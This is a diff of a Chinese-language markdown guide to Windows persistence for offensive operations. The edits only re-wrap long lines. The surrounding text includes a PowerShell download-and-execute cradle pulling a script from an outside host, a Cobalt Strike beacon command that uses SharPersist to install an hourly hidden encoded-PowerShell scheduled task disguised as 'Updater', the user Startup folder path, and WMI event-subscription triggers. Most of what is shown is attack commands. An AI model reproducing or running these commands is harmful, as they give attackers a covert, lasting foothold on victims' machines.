@@ -52,7 +52,10 @@ echo -n 'IEX (New-Object Net.WebClient).DownloadString("http://nickelviper.com/a
 **Cobalt Strike Beacon执行**:
 ```
 
-beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t schtask -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -n "Updater" -m add -o hourly
+beacon> execute-assembly
+C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t schtask -c
+"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden
+-enc <base64>" -n "Updater" -m add -o hourly
 
 ```
 
@@ -83,7 +86,8 @@ schtasks /run /tn "任务名"
 
 ### 3.1 用户启动文件夹
 
-位置: `C:\Users\<用户名>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
+位置: `C:\Users\<用户名>\AppData\Roaming\Microsoft\Windows\Start
+Menu\Programs\Startup`
 
 **使用 SharPersist**:
 
@@ -195,10 +199,15 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 
 ### 6.2 触发器示例
 
-- **特定进程启动**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name='notepad.exe'`
-- **用户登录**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_LogonSession'`
-- **USB设备插入**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance ISA 'Win32_DiskDrive'`
-- **特定时间**: `SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_LocalTime' AND TargetInstance.Hour=14 AND TargetInstance.Minute=30`
+- **特定进程启动**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE
+  TargetInstance ISA 'Win32_Process' AND TargetInstance.Name='notepad.exe'`
+- **用户登录**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE TargetInstance
+  ISA 'Win32_LogonSession'`
+- **USB设备插入**: `SELECT * FROM __InstanceCreationEvent WITHIN 5 WHERE
+  TargetInstance ISA 'Win32_DiskDrive'`
+- **特定时间**: `SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE
+  TargetInstance ISA 'Win32_LocalTime' AND TargetInstance.Hour=14 AND
+  TargetInstance.Minute=30`
 
 ### 6.3 使用 PowerLurk 创建
 
